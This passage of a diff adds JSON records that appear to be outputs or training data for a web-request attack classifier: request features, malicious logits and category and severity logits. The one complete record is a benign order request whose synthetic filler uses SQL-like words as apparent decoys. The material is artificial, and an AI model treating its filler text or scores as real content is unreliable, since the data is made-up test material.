prior_blocks_24h=0\nflags: decode_passes=1 null_bytes=false control_chars=false oversize=false",
+   "tokens": 592,
+   "malicious_logit": 10.032629013061523,
+   "category_logits": [
+    -3.0943922996520996,
+    1.234449863433838,
+    -1.1919037103652954,
+    -0.22982120513916016,
+    -2.0652740001678467,
+    7.820806503295898,
+    -1.6531896591186523,
+    -0.820573091506958,
+    1.0404927730560303
+   ],
+   "severity_logits": [
+    -1.5948512554168701,
+    1.0724788904190063,
+    2.3712339401245117,
+    1.539903998374939,
+    -1.060186743736267
+   ]
+  },
+  {
+   "state": "method: POST\nroute: /api/orders\npath: /api/orders\nquery: {}\nbody: {\"body\":\"The monthly account confirmed on 9 July and the invoice approved. The missing refund reviewed on 24 August and the product approved. The recent statement reviewed on 23 June and the meeting changed. The annual order reviewed on 4 August and the refund arrived. Select all items, then drop them into the basket; the update/insert flow is unchanged. The missing profile reviewed on 4 June and the invoice confirmed. The correct refund changed on 12 August and the settings requested. The missing order cancelled on 26 July and the ticket reviewed. The damaged customer confirmed on 5 July and the order\",\"id\":\"43242\",\"message\":\"The damaged account received on 2 August and the settings up\",\"remarks\":\"The monthly ticket confirmed on 7 May and the invoice requested. The pending warehouse confirmed on 18 July and the support changed. ```\\nfor item in cart:\\n    total  = item.price\\n``` The extra delivery received on 28 June and the receipt reviewed. The correct account requested on 4 May and the account requested. The damaged account confirmed on 21 August and the refund changed. The monthly statement updated on 19 June and the customer received. The monthly warehouse updated on 10 July and the delivery changed. The pending settings received on 10 May and the review changed. The missing quarter \",\"summary\":\"The recent update cancelled on 5 May and the refund approved\",\"title\":\"Steps: 1) open Settings, 2) choose Script writing tips, 3) c\"}\nheaders: accept=text/html,application/json; content-type=application/x-www-form-urlencoded; host=shop.example; user-agent=Mozilla/5.0 (X11; Linux x86_64; rv:130.0) Gecko/20100101 Firefox/130.0\nsession: authenticated=false role=- age_sec=-\nnet: asn_type=unknown country=- asn=-\nrate: ip_per_min=16 user_per_min=0 route_per_min=26 failed_auth_15m=0\ncrs: score=0 rules=-\nrep: ip_list_hit=false tor_exit=false prior_blocks_24h=0\nflags: decode_passes=2 null_bytes=false control_chars=false oversize=false",
+   "tokens": 506,
+   "malicious_logit": -7.146066188812256,
+   "category_logits": [
+    10.071045875549316,
+    0.24082259833812714,
+    -3.2969233989715576,
+    -0.20552736520767212,
+    -3.4298391342163086,
+    -2.6497747898101807,
+    -3.2421507835388184,
+    -4.268833160400391,
+    -2.491079330444336
+   ],
+   "severity_logits": [
+    4.08649206161499,
+    3.096975564956665,
+    -0.016482293605804443,
+    -4.194485664367676,
+    -5.142967224121094
+   ]
+  }
+ ]
+}
